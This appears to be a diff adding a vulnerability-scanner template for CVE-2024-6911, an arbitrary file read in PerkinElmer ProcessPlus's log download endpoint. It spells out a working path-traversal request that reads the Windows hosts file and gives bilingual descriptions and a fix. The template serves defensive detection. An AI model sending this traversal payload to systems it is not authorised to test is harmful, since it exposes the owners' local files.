@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-perkinelmer-logdownload-file-read
+CVEId: CVE-2024-6911
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ProcessPlus/Log/Download/?filename=..\..\..\..\..\..\Windows\System32\drivers\etc\hosts&filenameWithSerialNumber=_Errors_2102162.log'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: filename 参数反斜杠穿越读取 Windows hosts 文件验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: localhost
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: PerkinElmer ProcessPlus
+Lang: []
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PerkinElmer ProcessPlus Log/Download 任意文件读取（CVE-2024-6911）
+    Description: |
+      PerkinElmer ProcessPlus 1.11.6507.0 的 /ProcessPlus/Log/Download/ 接口 filename 参数
+      未做路径校验，可用反斜杠穿越读取任意本地文件（CVE-2024-6911）。
+      判定依据（文件内容回显）：读取 Windows hosts 文件，只有响应包含 localhost 解析记录
+      才判定漏洞，误报率较低。
+      已知边界：仅适用 Windows 部署；hosts 被清空/重写的极端环境会漏报。
+    Solution: |
+      升级 ProcessPlus 修复版本；对 filename 参数做白名单校验。
+  en:
+    Name: PerkinElmer ProcessPlus Log/Download Arbitrary File Read (CVE-2024-6911)
+    Description: |
+      The filename parameter of /ProcessPlus/Log/Download/ in PerkinElmer ProcessPlus
+      1.11.6507.0 lacks path validation, allowing backslash traversal to read arbitrary local
+      files (CVE-2024-6911).
+      Detection (file content echo): reads the Windows hosts file and requires the localhost entry
+      in the response.
+      Known limits: Windows deployments only; heavily sanitized hosts files may cause misses.
+    Solution: |
+      Upgrade ProcessPlus; whitelist the filename parameter.
